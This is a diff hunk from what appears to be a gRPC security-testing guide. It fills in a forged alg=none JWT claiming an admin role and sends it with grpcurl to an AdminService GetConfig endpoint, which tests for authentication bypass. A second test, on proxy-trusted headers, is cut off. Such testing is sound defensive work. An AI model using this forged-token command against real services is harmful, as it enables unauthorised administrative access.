@@ -104,7 +104,7 @@ done
 ```bash
 # (a) Forged bearer / alg=none JWT in the authorization metadata
 grpcurl -plaintext $TARGET:50051 \
-  -H "authorization: Bearer <BEARER-REDACTED>" \
+  -H "authorization: Bearer eyJhbGciOiJub25lIn0.eyJyb2xlIjoiYWRtaW4iLCJzdWIiOiIxIn0." \
   -d '{}' admin.AdminService/GetConfig
 
 # (b) Backend-trusts-proxy headers: many gRPC backends authenticate at Envoy and
